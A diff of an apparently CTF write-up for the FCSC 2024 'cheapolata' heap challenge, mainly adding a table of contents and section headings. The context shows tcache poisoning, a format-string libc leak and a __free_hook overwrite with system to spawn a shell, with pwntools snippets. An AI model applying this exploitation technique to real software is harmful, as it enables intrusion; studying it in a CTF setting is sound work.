@@ -7,11 +7,28 @@ date: 2026-07-24
 notable: true
 ---
 
-## FCSC 2024 - pwn - cheapolata - medium
+<pre class="article-toc">
+    ~ {{ page.title }} ~
 
-this challenge runs on glibc-2.27, double free protection and safe-linking are non-existent in this version, the challenge's source code is provided
-the challenge implements its own libc `__free_hook` wrapper for "safety" but the wrapper trusts a plain global variable (`old_free_hook`) that lives on attacker-writable memory
-firstly, we corrupt the tcache freelist to get an allocation landing directly on `old_free_hook`, and overwrite it with `printf@plt`, `free()` on a chunk containing `"%25$p"`
+    <span class="toc-rule">--[ Table of contents</span>
+      <span class="toc-num">1</span> - <a href="#the-__free_hook-wrapper">The __free_hook wrapper</a>
+      <span class="toc-num">2</span> - <a href="#tcache-poisoning">Tcache poisoning</a>
+      <span class="toc-num">3</span> - <a href="#leaking-libc">Leaking libc</a>
+      <span class="toc-num">4</span> - <a href="#gaining-rce">Gaining RCE</a>
+    <span class="toc-rule">~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~</span>
+</pre>
+
+
+
+This challenge runs on glibc-2.27, double free protection and safe-linking are non-existent in this version, the challenge's source code is provided.
+
+### The __free_hook wrapper
+
+The challenge implements its own libc `__free_hook` wrapper for "safety" but the wrapper trusts a plain global variable (`old_free_hook`) that lives on attacker writable memory
+
+### Tcache poisoning
+
+firstly, we corrupt the tcache bin to get an allocation landing directly on `old_free_hook`, and overwrite it with `printf@plt`, `free()` on a chunk containing `"%25$p"`
 
 ```python
 old_free_hook = elf.sym['old_free_hook']
@@ -33,6 +50,7 @@ malloc(b'20', b'%25$p')
 free()
 ```
 
+### Leaking libc
 
 now the program's hook-restoration logic installs `__free_hook = old_free_hook` (now `printf@plt`) right before calling the real `free()`, so `free()` ends up calling `printf("%25$p")` on our data. this leaks a libc stack value which we use to calculate the libc base
 ```c
@@ -75,6 +93,8 @@ libc.address = libc_start_main - 621607
 log.info(f'libc base: {hex(libc.address)}')
 ```
 
+### Gaining RCE 
+
 we now repeat the same tcache-poisoning primitive against the real `__free_hook`, overwriting it directly with `system@libc` 
 allocate a chunk containing "/bin/sh" and free it → `system("/bin/sh")`
 
@@ -88,10 +108,9 @@ malloc(b"20", b"/bin/sh")
 free()
 ```
     
-
 we then construct the final solve script to exploit the binary:
 
-
+~~~ solve.py~~~
 ```python
 from pwn import *
 
